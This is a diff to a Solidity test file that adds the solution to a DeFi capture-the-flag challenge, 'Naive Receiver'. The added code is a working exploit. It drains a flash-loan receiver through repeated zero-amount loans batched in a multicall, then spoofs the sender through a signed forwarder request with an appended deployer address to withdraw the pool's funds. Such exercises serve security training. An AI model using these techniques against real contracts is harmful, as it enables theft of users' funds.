@@ -77,7 +77,31 @@ contract NaiveReceiverChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_naiveReceiver() public checkSolvedByPlayer {
-        
+    bytes[] memory calls = new bytes[](10);
+    for (uint256 i = 0; i < 10; i++) {
+        calls[i] = abi.encodeWithSelector(NaiveReceiverPool.flashLoan.selector, receiver, address(weth), 0, "");}
+    pool.multicall(calls);
+            bytes[] memory calls2 = new bytes[](1);
+        calls2[0] = abi.encodePacked(
+            abi.encodeWithSelector(NaiveReceiverPool.withdraw.selector, 1010e18, payable(recovery)),
+            deployer
+        );
+        bytes memory data = abi.encodeWithSelector(Multicall.multicall.selector, calls2);
+                BasicForwarder.Request memory request = BasicForwarder.Request({
+            from: player,
+            target: address(pool),
+            value: 0,
+            gas: 1000000,
+            nonce: 0,
+            data: data,
+            deadline: block.timestamp + 100
+        });
+
+        bytes32 digest = keccak256(abi.encodePacked("\x19\x01", forwarder.domainSeparator(), forwarder.getDataHash(request)));
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(playerPk, digest);
+        bytes memory signature = abi.encodePacked(r, s, v);
+
+        forwarder.execute(request, signature);
     }
 
     /**
